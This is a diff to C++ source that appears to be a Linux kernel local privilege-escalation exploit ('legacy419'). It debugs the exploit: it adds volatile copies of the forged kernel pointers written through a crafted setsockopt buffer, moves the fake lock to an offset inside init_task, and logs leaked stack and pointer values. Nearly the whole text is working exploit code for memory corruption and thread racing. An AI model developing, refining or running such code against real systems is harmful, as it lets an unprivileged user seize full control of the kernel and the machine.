@@ -95,6 +95,8 @@ namespace lsprivilege::session::backend {
             /* stage state */
             uint64_t stack_base = 0, fake_lock = 0, zero_val = 0, zero_tgt = 0;
             uint64_t pc = 0, right = 0, lock = 0, task = 0;
+            volatile uint64_t dbg_pc = 0, dbg_right = 0, dbg_task = 0, dbg_lock = 0;
+            volatile uint32_t dbg_prio = 0;
             volatile int h_locked = 0, h_unlock = 0;
             volatile int t1_go = 0, t1_owns_l = 0, t1_blocked_m1 = 0, t1_done = 0, t1_ret = 0;
             volatile int t2_go = 0, t2_owns_m1 = 0, t2_done = 0, t2_ret = 0;
@@ -326,20 +328,25 @@ namespace lsprivilege::session::backend {
             {
                 unsigned char buf[0x108]{};
                 uint16_t af = AF_INET;
+                const uint64_t v_pc = s->pc, v_right = s->right;
+                const uint64_t v_task = s->task, v_lock = s->lock;
+                const uint32_t v_prio = 111;
+                s->dbg_pc = v_pc; s->dbg_right = v_right;
+                s->dbg_task = v_task; s->dbg_lock = v_lock;
+                s->dbg_prio = v_prio;
                 memcpy(buf + 8, &af, 2);
                 memcpy(buf + 0x88, &af, 2);
-                memcpy(buf + 0x78 + 0x00, &s->pc, 8);
-                memcpy(buf + 0x78 + 0x08, &s->right, 8);
+                memcpy(buf + 0x78 + 0x00, &v_pc, 8);
+                memcpy(buf + 0x78 + 0x08, &v_right, 8);
                 const uint64_t zero = 0;
                 /* W_LEFT (0x10) lands on the gsr_source family at 0x88; the
                  * copy_from_user has already happened, so the setsockopt
                  * returns an error after stamping, exactly like the proven
                  * payload. W_DLINE (0x48) is zeroed as well. */
                 memcpy(buf + 0x78 + 0x10, &zero, 8);
-                memcpy(buf + 0x78 + 0x30, &s->task, 8);
-                memcpy(buf + 0x78 + 0x38, &s->lock, 8);
-                uint32_t prio = 111;
-                memcpy(buf + 0x78 + 0x40, &prio, 4);
+                memcpy(buf + 0x78 + 0x30, &v_task, 8);
+                memcpy(buf + 0x78 + 0x38, &v_lock, 8);
+                memcpy(buf + 0x78 + 0x40, &v_prio, 4);
                 memcpy(buf + 0x78 + 0x48, &zero, 8);
                 errno = 0;
                 const int sr = setsockopt(s->sock, IPPROTO_IP, 43, buf, sizeof(buf));
@@ -409,7 +416,11 @@ namespace lsprivilege::session::backend {
             for (int i = 0; i < 3000 && !s.stack_base; i++) ms(1);
             if (!s.stack_base) { log_sync("[-] legacy419: stage W stack leak failed\n"); return false; }
             log_sync("legacy419: stage stack=%016llx\n", (unsigned long long) s.stack_base);
-            s.fake_lock = s.stack_base + 0x100;
+            /* Diagnostic: use init_task.pi_waiters (guaranteed-zero
+             * rb_root_cached/pi_top_task/pi_blocked_on region) instead of
+             * W's stack page, to test whether the stack-derived fake lock is
+             * the trigger fault. */
+            s.fake_lock = s.text + s.init_task + 0x898;
             s.lock = s.fake_lock;
             pthread_create(&thH, nullptr, h_thr, &s);
             pthread_create(&thT1, nullptr, t1_thr, &s);
@@ -444,6 +455,10 @@ namespace lsprivilege::session::backend {
             log_sync("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
                     s.stamp_ret, (unsigned long long) s.pc, (unsigned long long) s.right,
                     (unsigned long long) s.task, (unsigned long long) s.lock);
+            log_sync("legacy419: w saw pc=%016llx right=%016llx task=%016llx lock=%016llx prio=%u t2_ret=%d w_ret=%d\n",
+                    (unsigned long long) s.dbg_pc, (unsigned long long) s.dbg_right,
+                    (unsigned long long) s.dbg_task, (unsigned long long) s.dbg_lock,
+                    (unsigned) s.dbg_prio, s.t2_ret, s.w_ret);
             {
                 errno = 0;
                 const int pr = setpriority(PRIO_PROCESS, (id_t) s.tid_hb, -10);
